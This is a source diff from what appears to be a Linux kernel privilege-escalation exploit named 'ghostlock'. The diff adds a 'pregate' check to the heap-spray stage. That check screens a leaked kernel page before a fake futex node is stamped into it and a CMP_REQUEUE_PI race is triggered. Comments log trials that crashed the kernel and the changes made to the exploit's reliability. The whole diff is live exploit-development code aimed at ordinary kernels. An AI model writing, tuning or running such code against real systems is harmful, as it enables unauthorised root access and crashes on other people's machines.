@@ -8,6 +8,7 @@
 #include <sys/stat.h>
 #include <sys/syscall.h>
 #include "route/route_policy.hpp"
+#include "race/pregate.hpp"
 #include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
 #include "kernel/target.h"
@@ -795,6 +796,80 @@ namespace ghostlock::support {
                 "believed=%016zx\n",
                 (size_t) leaked, (size_t) base, (size_t) kernel::SKB_SEND_SIZE,
                 kernel::SKB_RECLAIM_SENDS, (size_t) base);
+        /* pass7.3 (DIAGNOSIS18): pre-stamp hot-page gate - the PRIMARY
+         * hotness signal. Every earlier gate read the node fields from the
+         * LOCAL spray buffer, which payload_builder stamps with its own
+         * template word BEFORE any gate runs, so that word can never reflect
+         * the kernel page's real content (trials 70/71: constant 0x8c across
+         * different kernel addresses; trial 72: SAFE -> fired -> S9 panic on
+         * a hot page). This gate judges the node region of the believed page
+         * BEFORE prepare_skb_payload() stamps and before CMP_REQUEUE_PI:
+         * HOT/READFAIL veto THIS page (return 0 -> prepare_good_kernel_page
+         * retries with a fresh spray within the existing
+         * heap_prepare_max_attempts ceiling, then fails the attempt cleanly),
+         * COLD proceeds to stamp + requeue as today. The post-deposit
+         * walk-replay buffer gate (threads.cpp) stays as the second line.
+         *
+         * DORMANT until a kernel-content reader exists (DIAGNOSIS18 §3):
+         * pregate::kPageReaderAvailable is false in this tree, so every page
+         * logs verdict=UNVERIFIED action=proceed and the trial-72 behavior is
+         * preserved; the eager durable line still records the page/node VA
+         * chosen per attempt so panics correlate with page choice meanwhile. */
+        {
+            const bool pg_tcp_layout = route::route_capability(
+                    session::g_exploit_session.profile,
+                    [](auto policy) {
+                        return std::decay_t<decltype(policy)>::tcp_payload_layout;
+                    });
+            /* Same geometry prepare_skb_payload() uses for fake_w0:
+             * base + payload_delta + W0_OFF (select: SKB_DATA_DELTA=-0xe80,
+             * tcp: 0). trial 72: page+0x300 == fake_w0. */
+            const uintptr_t pg_node_va =
+                    base + static_cast<uintptr_t>(pg_tcp_layout
+                                                        ? 0
+                                                        : kernel::SKB_DATA_DELTA) +
+                    kernel::W0_OFF;
+            const race::pregate::Decision pg =
+                    race::pregate::evaluate_node_region(
+                            pg_node_va,
+                            race::pregate::Ranges{kernel::DIRECT_MAP_BASE,
+                                                  kernel::g_direct_map_end});
+            char pregateline[192];
+            if (!pg.verified) {
+                (void) snprintf(
+                        pregateline, sizeof(pregateline),
+                        "PREGATE page=%016zx node=%016zx verdict=UNVERIFIED "
+                        "field=- task=- prio=- lock=- action=proceed",
+                        (size_t) base, (size_t) pg_node_va);
+            } else {
+                const race::pregate::Verdict &pv = pg.verdict;
+                (void) snprintf(
+                        pregateline, sizeof(pregateline),
+                        "PREGATE page=%016zx node=%016zx verdict=%s field=%s "
+                        "task=%016llx prio=%05u lock=%016llx action=%s",
+                        (size_t) base, (size_t) pg_node_va,
+                        pv.kind == race::pregate::Kind::Hot
+                                ? "HOT"
+                                : (pv.kind == race::pregate::Kind::Cold
+                                            ? "COLD"
+                                            : "READFAIL"),
+                        pv.field, (unsigned long long) pv.task, pv.prio,
+                        (unsigned long long) pv.lock,
+                        pg.veto() ? "skip" : "proceed");
+            }
+            pr_info("%s\n", pregateline);
+            if (pg.veto()) {
+                /* Fail-closed skip: same cleanup shape as the other
+                 * collision-discovery failure returns above; the retry loop
+                 * draws a fresh mm leak (and therefore a fresh page). */
+                snitch.reset();
+                for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
+                    kill_child(prepare_ctx.childs[i]);
+                }
+                cleanup_page_prepare_state();
+                return 0;
+            }
+        }
         trial_stage("SPRAY:payload_build_begin");
         if (!prepare_skb_payload(base, request)) {
             snitch.reset();
